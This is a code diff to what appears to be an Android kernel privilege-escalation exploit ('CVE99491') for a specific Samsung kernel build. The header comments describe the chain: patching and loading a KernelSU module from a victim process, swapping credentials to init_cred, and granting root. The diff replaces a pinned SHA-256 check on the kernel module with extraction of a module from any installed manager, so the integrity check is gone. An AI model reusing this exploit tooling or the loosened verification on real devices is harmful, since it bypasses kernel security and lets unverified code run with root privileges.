@@ -6,21 +6,28 @@
  * flow as the 98260 app:
  *
  *   - fail closed unless uname -r is exactly the S26U build this port was
- *     derived for, a KernelSU manager (including OneSU) is installed, and the
- *     module SHA-256 is the pinned OneSU 6.12 image;
+ *     derived for and a KernelSU manager is installed;
+ *   - extract the selected manager's own kernelsu.ko (for this device's
+ *     KMI, e.g. android16-6.12) from its ksud embedded assets via
+ *     `ksud debug extract-binary` — any KernelSU-family manager works,
+ *     there is no pinned module/vendor lock-in. A bundled ksu_module.bin
+ *     staged beside the binary is only a fallback, and CVE99491_MODULE
+ *     still forces a specific file;
  *   - patch the module for this boot with ko_patch.c (vermagic, kallsyms
- *     VAs from the pinned ko-syms table, track_throne -> init_cred); the
- *     pinned module keeps its own late-load flag, so OneSU reports
- *     "Working [Jailbreak mode]";
+ *     VAs from the ko-syms table, manager appid seeding); the module
+ *     keeps its own late-load flag, so the manager reports working in
+ *     "jailbreak mode";
  *   - the victim child loads it with finit_module(..., "allow_shell=1");
  *   - GRANT_ROOT through the KernelSU reboot magic, then install ksud and
  *     verify su from the parent.
  *
- * Nothing here is embedded: the module, ko-syms table and ksud are staged
- * beside the binary (or overridable with CVE99491_MODULE / CVE99491_SYMS /
- * CVE99491_KSUD).
+ * Nothing here is embedded in this binary: the ko-syms table is staged
+ * beside it (CVE99491_SYMS), ksud is copied from the selected manager's
+ * libksud.so, and the kernel module is extracted from that ksud at run
+ * time (CVE99491_MODULE / CVE99491_KMI override both).
  */
 #define _GNU_SOURCE
+#include <ctype.h>
 #include <errno.h>
 #include <fcntl.h>
 #include <signal.h>
@@ -40,8 +47,8 @@
 #include "s26u_runtime.h"
 #define KREL_S26U_DEFAULT "6.12.69-android16-6-pef2bbf9-abogkiS947BXXU7ZZLC-4k"
 #define KSU_PKG   "me.weishu.kernelsu"
-#define MODULE_SHA256 \
-    "0a45fdd0e95a3bbf7776a6e404dfd4d736590ed6ef9e3b817696802839215ec2"
+#define KSU_EXTRACTED "/data/local/tmp/99491-ksu-extracted.ko"
+#define KMI_FALLBACK "android16-6.12"
 
 #define KSU_MAGIC1 0xdeadbeefU
 #define KSU_MAGIC2 0xcafebabeU
@@ -523,6 +530,235 @@ static int find_manager(char *apk, size_t apkcap, char *lib, size_t libcap,
     return -1;
 }
 
+/* ------------------------------------------- dynamic manager module */
+
+/* Trim leading/trailing whitespace (incl. CR/LF) in place. */
+static void trim_inplace(char *s)
+{
+    char *e;
+
+    while (*s && isspace((unsigned char)*s))
+        memmove(s, s + 1, strlen(s));
+    e = s + strlen(s);
+    while (e > s && isspace((unsigned char)e[-1]))
+        *--e = 0;
+}
+
+static int valid_kmi(const char *s)
+{
+    const char *p;
+
+    if (!s || !*s || !strstr(s, "android") || !strchr(s, '-'))
+        return 0;
+    for (p = s; *p; p++) {
+        if (!isalnum((unsigned char)*p) && *p != '-' && *p != '.' &&
+            *p != '_')
+            return 0;
+    }
+    return 1;
+}
+
+/*
+ * "6.12.69-android16-6-..." (uname -r) -> "android16-6.12" (KMI name).
+ * Same derivation as ksud's parse_kmi_from_uname
+ * (`(\d+\.\d+)(?:\S+)?(android\d+)`): kernel major.minor from the front
+ * of uname, Android major from the "android<N>" component.
+ */
+static int kmi_from_release(const char *rel, char *out, size_t cap)
+{
+    const char *p, *a;
+    char *end;
+    long a1, k1, k2;
+
+    if (!rel || !isdigit((unsigned char)*rel))
+        return -1;
+    k1 = strtol(rel, &end, 10);
+    if (end == rel || *end != '.')
+        return -1;
+    p = end + 1;
+    if (!isdigit((unsigned char)*p))
+        return -1;
+    k2 = strtol(p, &end, 10);
+    if (end == p)
+        return -1;
+    a = strstr(rel, "android");
+    if (!a)
+        return -1;
+    p = a + strlen("android");
+    if (!isdigit((unsigned char)*p))
+        return -1;
+    a1 = strtol(p, &end, 10);
+    if (end == p)
+        return -1;
+    if (snprintf(out, cap, "android%ld-%ld.%ld", a1, k1, k2) >= (int)cap)
+        return -1;
+    return 0;
+}
+
+static void add_kmi_candidate(char cands[][64], int *n, int max,
+                              const char *kmi)
+{
+    int i;
+
+    if (!valid_kmi(kmi))
+        return;
+    for (i = 0; i < *n; i++) {
+        if (!strcmp(cands[i], kmi))
+            return;
+    }
+    if (*n < max) {
+        snprintf(cands[*n], 64, "%s", kmi);
+        (*n)++;
+    }
+}
+
+/* 1 if kmi appears as a whole line/token in the supported-kmi output. */
+static int kmi_supported(const char *list, const char *kmi)
+{
+    size_t len = strlen(kmi);
+    const char *p = list;
+
+    while ((p = strstr(p, kmi)) != NULL) {
+        int before_ok = (p == list || p[-1] == '\n' || p[-1] == '\r' ||
+                         p[-1] == ' ' || p[-1] == '\t');
+        char after = p[len];
+        int after_ok = (after == 0 || after == '\n' || after == '\r' ||
+                        after == ' ' || after == '\t');
+
+        if (before_ok && after_ok)
+            return 1;
+        p += len;
+    }
+    return 0;
+}
+
+/* Sanity-check a candidate module: aarch64 ET_REL ELF, non-trivial size. */
+static int is_aarch64_ko(const char *path)
+{
+    unsigned char hdr[20];
+    struct stat st;
+    int fd = open(path, O_RDONLY | O_CLOEXEC);
+    ssize_t n;
+
+    if (fd < 0)
+        return 0;
+    n = read(fd, hdr, sizeof(hdr));
+    close(fd);
+    if (n != (ssize_t)sizeof(hdr))
+        return 0;
+    if (memcmp(hdr, "\x7f" "ELF", 4) != 0)
+        return 0;
+    if ((uint16_t)(hdr[16] | (hdr[17] << 8)) != 1)     /* ET_REL */
+        return 0;
+    if ((uint16_t)(hdr[18] | (hdr[19] << 8)) != 0xb7) /* EM_AARCH64 */
+        return 0;
+    if (stat(path, &st) != 0 || st.st_size < 4096)
+        return 0;
+    return 1;
+}
+
+/* Ask the manager's own ksud to dump its embedded <kmi>_kernelsu.ko. */
+static int extract_manager_ko(const char *ksud, const char *kmi,
+                              const char *dst)
+{
+    char asset[96];
+    char out[1024] = "";
+    char *av[6];
+    int rc;
+
+    snprintf(asset, sizeof(asset), "%s_kernelsu.ko", kmi);
+    unlink(dst);
+    av[0] = (char *)ksud;
+    av[1] = (char *)"debug";
+    av[2] = (char *)"extract-binary";
+    av[3] = asset;
+    av[4] = (char *)dst;
+    av[5] = NULL;
+    rc = run_argv(av, out, sizeof(out), 30000);
+    trim_inplace(out);
+    printf("[ksu] ksud extract-binary %s -> %s rc=%d%s%s\n", asset, dst, rc,
+           out[0] ? ": " : "", out);
+    if (rc != 0)
+        return -1;
+    if (!is_aarch64_ko(dst)) {
+        printf("[-] extracted %s is not an aarch64 ET_REL kernel module\n",
+               dst);
+        unlink(dst);
+        return -1;
+    }
+    return 0;
+}
+
+/*
+ * Extract the selected manager's KO for this device's KMI from its ksud.
+ * Candidate KMIs, in order: $CVE99491_KMI, `ksud boot-info current-kmi`,
+ * the KMI parsed from uname -r, and KMI_FALLBACK (android16-6.12). When
+ * ksud reports a supported-KMI list, candidates outside it are skipped.
+ * Returns KSU_EXTRACTED on success, NULL if every candidate failed
+ * (caller then falls back to a bundled ksu_module.bin, if staged).
+ */
+static const char *extract_module_for_manager(const char *ksud,
+                                              const char *release)
+{
+    static char cands[6][64];
+    static char supported[8192];
+    char cur[256] = "";
+    char parsed[64];
+    int n = 0, have_supported, i;
+    const char *env_kmi = getenv("CVE99491_KMI");
+    char *av_cur[] = { (char *)ksud, (char *)"boot-info",
+                       (char *)"current-kmi", NULL };
+    char *av_sup[] = { (char *)ksud, (char *)"boot-info",
+                       (char *)"supported-kmi", NULL };
+    char *nl;
+
+    printf("[ksu] extracting KO from manager ksud (%s)\n", ksud);
+
+    supported[0] = 0;
+    have_supported = (run_argv(av_sup, supported, sizeof(supported),
+                               15000) == 0 && supported[0] != 0);
+    if (have_supported) {
+        printf("[ksu] manager supported KMIs:\n%s%s", supported,
+               supported[strlen(supported) - 1] == '\n' ? "" : "\n");
+    }
+
+    if (run_argv(av_cur, cur, sizeof(cur), 15000) == 0) {
+        trim_inplace(cur);
+        nl = strchr(cur, '\n'); /* first line only */
+        if (nl)
+            *nl = 0;
+        trim_inplace(cur);
+    } else {
+        cur[0] = 0;
+    }
+
+    add_kmi_candidate(cands, &n, 6, env_kmi);
+    add_kmi_candidate(cands, &n, 6, cur);
+    if (kmi_from_release(release, parsed, sizeof(parsed)) == 0)
+        add_kmi_candidate(cands, &n, 6, parsed);
+    add_kmi_candidate(cands, &n, 6, KMI_FALLBACK);
+
+    for (i = 0; i < n; i++) {
+        if (have_supported && !kmi_supported(supported, cands[i])) {
+            printf("[ksu] KMI %s not in manager supported list; skipping\n",
+                   cands[i]);
+            continue;
+        }
+        printf("[ksu] trying manager KO for KMI %s\n", cands[i]);
+        if (extract_manager_ko(ksud, cands[i], KSU_EXTRACTED) == 0) {
+            printf("[ksu] extracted manager KO: %s (KMI %s)\n",
+                   KSU_EXTRACTED, cands[i]);
+            setenv("CVE99491_KMI", cands[i], 1);
+            return KSU_EXTRACTED;
+        }
+    }
+    printf("[-] could not extract a KO from the manager's ksud for KMIs:");
+    for (i = 0; i < n; i++)
+        printf(" %s", cands[i]);
+    printf("\n");
+    return NULL;
+}
+
 /* ------------------------------------------------------------- materialize */
 
 int ksu_materialize(void)
@@ -565,25 +801,15 @@ int ksu_materialize(void)
 
     if (self_dir(dir, sizeof(dir)) != 0)
         dir[0] = 0;
-    module = pick_file("CVE99491_MODULE", dir, "ksu_module.bin", modbuf,
-                       sizeof(modbuf));
     syms = pick_file("CVE99491_SYMS", dir, "ko-syms.txt", symbuf,
                      sizeof(symbuf));
-    if (!module || !syms) {
-        printf("[-] stage ksu_module.bin and ko-syms.txt beside the binary\n");
+    if (!syms) {
+        printf("[-] stage ko-syms.txt beside the binary\n");
         return -1;
     }
-    if (sha256_file(module, shabuf) != 0) {
-        printf("[-] cannot hash %s\n", module);
-        return -1;
-    }
-    if (strcmp(shabuf, MODULE_SHA256) != 0) {
-        printf("[-] module hash mismatch: %s\n", shabuf);
-        printf("[-] expected %s; refusing to load\n", MODULE_SHA256);
-        return -1;
-    }
-    printf("[ksu] module=%s sha256=%s\n", module, shabuf);
 
+    /* Stage the selected manager's ksud first: the kernel module below
+     * is extracted from this ksud's embedded assets. */
     {
         const char *ks = getenv("CVE99491_KSUD_STAGE");
 
@@ -598,6 +824,39 @@ int ksu_materialize(void)
     }
     setenv("CVE99491_KSUD_STAGE", g_ksud, 1);
     printf("[ksu] ksud=%s\n", g_ksud);
+
+    /* Module selection: an explicit CVE99491_MODULE override wins
+     * (manual debugging / legacy flow); otherwise extract the selected
+     * manager's own KO for this device's KMI; otherwise fall back to a
+     * bundled ksu_module.bin staged beside the binary, if any. No
+     * module hash is pinned — the SHA-256 is logged for diagnosis only. */
+    {
+        const char *env_mod = getenv("CVE99491_MODULE");
+
+        if (env_mod && *env_mod && access(env_mod, R_OK) == 0) {
+            module = env_mod;
+            printf("[ksu] module override from CVE99491_MODULE: %s\n",
+                   module);
+        } else {
+            module = extract_module_for_manager(g_ksud, u.release);
+            if (!module) {
+                module = pick_file(NULL, dir, "ksu_module.bin", modbuf,
+                                   sizeof(modbuf));
+                if (module)
+                    printf("[!] manager KO extraction failed; using "
+                           "bundled fallback %s\n", module);
+            }
+        }
+    }
+    if (!module) {
+        printf("[-] no usable kernel module: manager KO extraction "
+               "failed and no bundled ksu_module.bin staged\n");
+        return -1;
+    }
+    if (sha256_file(module, shabuf) == 0)
+        printf("[ksu] module=%s sha256=%s\n", module, shabuf);
+    else
+        printf("[ksu] module=%s (hash unavailable)\n", module);
 
     snprintf(slide, sizeof(slide), "%#llx", g_slide);
     unlink(KO_PATCHED);
